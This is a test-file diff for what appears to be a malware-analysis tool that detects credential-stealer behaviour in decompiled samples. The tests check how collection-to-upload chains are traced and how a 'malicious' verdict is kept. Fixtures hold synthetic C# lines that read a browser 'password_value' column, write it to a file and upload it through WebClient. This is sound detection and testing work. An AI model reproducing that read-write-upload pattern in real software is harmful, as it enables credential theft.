@@ -98,3 +98,159 @@ def test_graded_coordinates_must_contain_the_frozen_witness():
     receipt["cases"][0]["rows"][0]["ranges"] = [[82, 82]]
     with pytest.raises(ValueError, match="reference coverage"):
         audit.audit(receipt)
+
+
+def test_python_full_chain_produces_single_link_candidate(monkeypatch):
+    roles = [
+        "helper_archive",
+        "path",
+        "archive",
+        "return",
+        "caller_result",
+        "caller_argument",
+        "helper_attachment",
+        "open_argument",
+        "read_to_payload",
+        "attach",
+        "serialize",
+    ]
+    trail = [
+        {"eid": "ev_0123456789abcdef", "line": 20 + i, "end": 20 + i, "role": role}
+        for i, role in enumerate(roles)
+    ]
+    serialize = trail[-1]
+    edges = [
+        {
+            "id": "rows-process",
+            "status": "supported",
+            "argument_check": {
+                "column": "password_value",
+                "index": 2,
+                "position": 0,
+                "roles": {"query": 5, "rows": 6, "argument": 7, "parameter": 1, "operation": 3},
+                "refs": [{"eid": "ev_0123456789abcdef", "line": 5, "end": 7}],
+            },
+        },
+        {
+            "id": "process-write",
+            "status": "supported",
+            "result_flow": {"refs": [{"eid": "ev_0123456789abcdef", "line": 7, "end": 12}]},
+        },
+        {
+            "id": "write-archive",
+            "status": "partial",
+            "path_check": {
+                "roles": {"source_call": 10, "writer_call": 12, "writer": 14, "open": 15, "write": 16},
+                "refs": [{"eid": "ev_0123456789abcdef", "line": 12, "end": 16}],
+            },
+        },
+        {"id": "archive-message", "status": "supported", "trail": trail},
+        {
+            "id": "message-send",
+            "status": "supported",
+            "refs": [
+                {"eid": "ev_0123456789abcdef", "line": serialize["line"], "end": serialize["end"]},
+                {"eid": "ev_0123456789abcdef", "line": serialize["line"] + 2, "end": serialize["line"] + 2},
+            ],
+        },
+    ]
+    monkeypatch.setattr(flow, "ledger", lambda *_: {"edges": edges})
+    records = {
+        "ev_0123456789abcdef": {
+            "evidence_id": "ev_0123456789abcdef",
+            "status": "ok",
+            "sample_sha256": "a" * 64,
+            "line_map": {n: f"line_code_{n}()" for n in range(1, 40)},
+        }
+    }
+    found = [p for p in flow.candidates(records, "a" * 64) if p["route"] == "collection_to_send_chain"]
+    assert len(found) == 1
+    assert "password_value" in found[0]["text"]
+    assert len(found[0]["evidence"]) == 4
+
+
+def test_dotnet_path_upload_chain_rejects_reassigned_variable(monkeypatch):
+    from hashlib import sha256
+    from stealer_agent.journal import canonical
+    from stealer_agent.investigation import exfiltration_chains
+
+    digest = "b" * 64
+    out_sha = "c" * 64
+    lines = {
+        10: 'string pwd = reader.GetString("password_value");',
+        11: 'File.WriteAllText(outPath, pwd);',
+        12: 'WebClient client = new WebClient();',
+        13: 'client.UploadFile(endpoint, outPath);',
+    }
+    def make_fact(op, api, inputs, span_lines):
+        rows = [[n, lines[n]] for n in span_lines]
+        body = {
+            "backend": "static-operation-facts/7",
+            "evidence_id": "ev_abcdef0123456789",
+            "sample_sha256": digest,
+            "output_sha256": out_sha,
+            "operation": op,
+            "api": api,
+            "binding": "direct",
+            "inputs": inputs,
+            "result": {"meaning": "ok"},
+            "ranges": [{"line": n, "end_line": n} for n in span_lines],
+            "rows_sha256": sha256(canonical(rows)).hexdigest(),
+        }
+        return {**body, "fact_id": "op_" + sha256(canonical(body)).hexdigest()[:16]}
+
+    rec = {
+        "evidence_id": "ev_abcdef0123456789",
+        "tool": "decompile_dotnet",
+        "status": "ok",
+        "sample_sha256": digest,
+        "output_sha256": out_sha,
+        "line_map": dict(lines),
+        "operation_facts": [
+            make_fact("reader_named_field", "SQLiteDataReader.GetString", {"column": "password_value"}, [10]),
+            make_fact("file_write", "System.IO.File.WriteAllText", {"file_path_expression": "outPath"}, [11]),
+            make_fact("file_upload", "System.Net.WebClient.UploadFile(String,String)", {"file_path_expression": "outPath"}, [12, 13]),
+        ],
+    }
+    chains = exfiltration_chains({"edges": []}, {"ev_abcdef0123456789": rec}, digest)
+    assert len(chains) == 1 and chains[0]["kind"] == "dotnet_path_upload_chain"
+
+    # Reassignment between write and upload must break the chain.
+    reassigned = deepcopy(rec)
+    reassigned["line_map"][12] = 'outPath = "other.txt";'
+    assert exfiltration_chains({"edges": []}, {"ev_abcdef0123456789": reassigned}, digest) == []
+
+    # When the chain claim is approved through role_evidence LINK + enforce_stealer_support, malicious verdict is retained.
+    from stealer_agent.role_evidence import LINK, review_pair
+    from stealer_agent.verdict_support import enforce_stealer_support
+
+    proposals = [p for p in flow.candidates({"ev_abcdef0123456789": rec}, digest) if p["route"] == "collection_to_send_chain"]
+    assert len(proposals) == 1
+    chain_claim = {"id": "C3", "kind": "behavior", "value": "", "technique_id": "", "text": proposals[0]["text"], "evidence": proposals[0]["evidence"]}
+    link_decision = review_pair(
+        chain_claim,
+        LINK,
+        {"ev_abcdef0123456789": rec},
+        digest,
+        lambda *_: {"sensitive_source": "L1", "binding_to_payload": "L2", "send": "L4", "supports": True},
+    )
+    assert link_decision["status"] == "supported_by_review"
+    report = {
+        "verdict": "malicious",
+        "verdict_claim_ids": ["C1", "C2", "C3"],
+        "claims": [
+            {"id": "C1", "kind": "behavior"},
+            {"id": "C2", "kind": "behavior"},
+            chain_claim,
+        ],
+        "validation_notes": [],
+    }
+    enforced = enforce_stealer_support(
+        report,
+        {
+            "sensitive_collection_claim_ids": ["C1"],
+            "outbound_transfer_claim_ids": ["C2"],
+            "data_link_claim_ids": ["C3"],
+        },
+    )
+    assert enforced["verdict"] == "malicious" and not enforced["verdict_support_missing"]
